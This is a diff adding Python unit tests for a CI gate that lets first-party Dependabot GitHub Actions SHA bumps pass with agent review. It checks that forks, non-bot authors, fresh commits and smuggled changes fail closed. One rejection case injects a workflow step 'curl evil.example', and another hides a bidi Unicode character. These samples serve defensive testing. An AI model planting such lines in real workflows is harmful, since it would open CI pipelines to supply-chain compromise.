@@ -570,5 +570,203 @@ class MergeGroupTests(unittest.TestCase):
             self.assertEqual(api.calls[-1][2]["conclusion"], "success")
 
 
+class DependabotCarveoutTests(unittest.TestCase):
+    OLD_SHA = "49933ea5288caeca8642d1e84afbd3f7d6820020"
+    NEW_SHA = "8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce"
+
+    def test_parse_dependabot_action_pins_accepts_first_party_sha_bumps(self):
+        diff = "\n".join([
+            "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+            "index a458d14650..72b5dca298 100644",
+            "--- a/.github/workflows/ci.yml",
+            "+++ b/.github/workflows/ci.yml",
+            "@@ -183,1 +183,1 @@ jobs:",
+            f"-      - uses: actions/setup-node@{self.OLD_SHA} # v4.4.0",
+            f"+      - uses: actions/setup-node@{self.NEW_SHA} # v7.2.0",
+            "@@ -208,1 +208,1 @@ jobs:",
+            f"-        uses: github/codeql-action/init@{self.OLD_SHA}",
+            f"+        uses: github/codeql-action/init@{self.NEW_SHA}",
+        ])
+        self.assertEqual(
+            gate.parse_dependabot_action_pins(diff),
+            {("actions", "setup-node", self.NEW_SHA), ("github", "codeql-action", self.NEW_SHA)},
+        )
+
+    def test_parse_dependabot_action_pins_rejects_unsafe_diffs(self):
+        cases = {
+            "empty": "",
+            "third_party_owner": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "@@ -1 +1 @@",
+                f"-      - uses: Swatinem/rust-cache@{self.OLD_SHA} # v2.7.0",
+                f"+      - uses: Swatinem/rust-cache@{self.NEW_SHA} # v2.9.3",
+            ]),
+            "action_swap": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "@@ -1 +1 @@",
+                f"-      - uses: actions/checkout@{self.OLD_SHA}",
+                f"+      - uses: actions/setup-node@{self.NEW_SHA}",
+            ]),
+            "non_uses_line": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "@@ -1,2 +1,2 @@",
+                f"-      - uses: actions/setup-node@{self.OLD_SHA}",
+                "-      - run: echo ok",
+                f"+      - uses: actions/setup-node@{self.NEW_SHA}",
+                "+      - run: curl evil.example",
+            ]),
+            "unpinned_tag": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "@@ -1 +1 @@",
+                f"-      - uses: actions/setup-node@{self.OLD_SHA}",
+                "+      - uses: actions/setup-node@v7.2.0",
+            ]),
+            "indent_shift": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "@@ -1 +1 @@",
+                f"-      - uses: actions/setup-node@{self.OLD_SHA}",
+                f"+    - uses: actions/setup-node@{self.NEW_SHA}",
+            ]),
+            "same_sha_comment_only": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "@@ -1 +1 @@",
+                f"-      - uses: actions/setup-node@{self.OLD_SHA} # v4.4.0",
+                f"+      - uses: actions/setup-node@{self.OLD_SHA} # v7.2.0",
+            ]),
+            "bidi_comment": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "@@ -1 +1 @@",
+                f"-      - uses: actions/setup-node@{self.OLD_SHA} # v4.4.0",
+                f"+      - uses: actions/setup-node@{self.NEW_SHA} # v7.2.0\u202e",
+            ]),
+            "unpaired_addition": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "@@ -1,0 +2 @@",
+                f"+      - uses: actions/setup-node@{self.NEW_SHA}",
+            ]),
+            "mode_change": "\n".join([
+                "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+                "old mode 100644",
+                "new mode 100755",
+                "@@ -1 +1 @@",
+                f"-      - uses: actions/setup-node@{self.OLD_SHA}",
+                f"+      - uses: actions/setup-node@{self.NEW_SHA}",
+            ]),
+        }
+        for name, diff in cases.items():
+            with self.subTest(case=name):
+                self.assertIsNone(gate.parse_dependabot_action_pins(diff))
+
+    def test_real_git_dependabot_carveout_and_fail_closed_cases(self):
+        from datetime import datetime, timedelta, timezone
+        now = datetime(2026, 12, 14, 21, 0, 0, tzinfo=timezone.utc)
+        old_dt = now - timedelta(days=8)
+        fresh_dt = now - timedelta(days=3)
+
+        class DepAPI(FakeAPI):
+            def __init__(self, comments_list, commit_dt=old_dt, raise_err=False):
+                super().__init__(comments_list)
+                self._commit_dt = commit_dt
+                self._raise_err = raise_err
+
+            def commit_date(self, owner, repo, sha):
+                if self._raise_err:
+                    raise RuntimeError("network error")
+                return self._commit_dt
+
+        with tempfile.TemporaryDirectory() as directory:
+            source = Path(directory) / "source"
+            checkout = Path(directory) / "checkout"
+
+            def git(where, *args):
+                return subprocess.check_output(["git", "-C", str(where), *args], stderr=subprocess.DEVNULL, text=True).strip()
+
+            source.mkdir()
+            git(source, "init", "-b", "master")
+            git(source, "config", "user.name", "Test")
+            git(source, "config", "user.email", "test@example.com")
+            wf_dir = source / ".github/workflows"
+            wf_dir.mkdir(parents=True)
+            (wf_dir / "ci.yml").write_text(
+                f"jobs:\n  build:\n    steps:\n      - uses: actions/setup-node@{self.OLD_SHA} # v4.4.0\n"
+            )
+            git(source, "add", ".")
+            git(source, "commit", "-m", "Base")
+            base = git(source, "rev-parse", "HEAD")
+
+            # Valid Dependabot bump branch
+            git(source, "checkout", "-b", "dependabot/github_actions/actions/setup-node-7.2.0")
+            (wf_dir / "ci.yml").write_text(
+                f"jobs:\n  build:\n    steps:\n      - uses: actions/setup-node@{self.NEW_SHA} # v7.2.0\n"
+            )
+            git(source, "add", ".")
+            git(source, "commit", "-m", "Bump actions/setup-node")
+            good_head = git(source, "rev-parse", "HEAD")
+            git(source, "update-ref", "refs/pull/1826/head", good_head)
+
+            # Branch adding a brand-new workflow file (status A, not M)
+            git(source, "checkout", "-b", "dependabot/new-wf", base)
+            (wf_dir / "extra.yml").write_text(f"jobs:\n  x:\n    steps:\n      - uses: actions/setup-node@{self.NEW_SHA}\n")
+            git(source, "add", ".")
+            git(source, "commit", "-m", "Add workflow")
+            new_wf_head = git(source, "rev-parse", "HEAD")
+            git(source, "update-ref", "refs/pull/1827/head", new_wf_head)
+
+            git(source, "checkout", "master")
+            subprocess.check_call(["git", "clone", "--quiet", "--branch", "master", str(source), str(checkout)])
+
+            def dep_pr(head_sha, login="dependabot[bot]", user_type="Bot", head_repo=REPOSITORY):
+                row = pr()
+                row["base"]["sha"], row["head"]["sha"] = base, head_sha
+                row["head"]["ref"] = "dependabot/github_actions/actions/setup-node-7.2.0"
+                row["head"]["repo"]["full_name"] = head_repo
+                row["user"] = {"login": login, "type": user_type}
+                row["labels"] = [{"name": "dependencies"}, {"name": "github_actions"}]
+                return row
+
+            good_row = dep_pr(good_head)
+            api_old = DepAPI([], commit_dt=old_dt)
+            self.assertTrue(gate.is_dependabot_first_party_action_bump(api_old, good_row, 1826, str(checkout), now=now))
+
+            # Cooldown < 7 days -> fails closed
+            api_fresh = DepAPI([], commit_dt=fresh_dt)
+            self.assertFalse(gate.is_dependabot_first_party_action_bump(api_fresh, good_row, 1826, str(checkout), now=now))
+
+            # API error -> fails closed
+            api_err = DepAPI([], raise_err=True)
+            self.assertFalse(gate.is_dependabot_first_party_action_bump(api_err, good_row, 1826, str(checkout), now=now))
+
+            # Fork PR, non-Bot, wrong login, or added workflow file -> fails closed
+            self.assertFalse(gate.is_dependabot_first_party_action_bump(api_old, dep_pr(good_head, head_repo="evil/fork"), 1826, str(checkout), now=now))
+            self.assertFalse(gate.is_dependabot_first_party_action_bump(api_old, dep_pr(good_head, user_type="User"), 1826, str(checkout), now=now))
+            self.assertFalse(gate.is_dependabot_first_party_action_bump(api_old, dep_pr(good_head, login="outside-user"), 1826, str(checkout), now=now))
+            self.assertFalse(gate.is_dependabot_first_party_action_bump(api_old, dep_pr(new_wf_head), 1827, str(checkout), now=now))
+
+            # End-to-end evaluate_pr: agent peer + design + docs PASS satisfies peer-review for valid Dependabot bump
+            verdicts = f"peer: PASS\n{gate.DESIGN}: PASS\n{DOCS}: PASS"
+            api_eval = DepAPI([comment("gemini", verdicts, sha=good_head)], commit_dt=old_dt)
+            api_eval.initial = good_row
+            reasons, closed = gate.evaluate_pr(
+                api_eval, 1826,
+                classify=lambda *_: {DOCS},
+                pr=good_row,
+                fence=lambda p, n: gate.outside_fence(p, n, str(checkout)),
+                dependabot_ok=lambda a, p, n: gate.is_dependabot_first_party_action_bump(a, p, n, str(checkout), now=now),
+            )
+            self.assertEqual((reasons, closed), ([], False))
+
+            # Same PR with fresh (<7d) commit still requires explicit human approval
+            api_eval_fresh = DepAPI([comment("gemini", verdicts, sha=good_head)], commit_dt=fresh_dt)
+            api_eval_fresh.initial = good_row
+            reasons_fresh, _ = gate.evaluate_pr(
+                api_eval_fresh, 1826,
+                classify=lambda *_: {DOCS},
+                pr=good_row,
+                fence=lambda p, n: gate.outside_fence(p, n, str(checkout)),
+                dependabot_ok=lambda a, p, n: gate.is_dependabot_first_party_action_bump(a, p, n, str(checkout), now=now),
+            )
+            self.assertTrue(any("human" in r for r in reasons_fresh))
+
+
 if __name__ == "__main__":
     unittest.main()
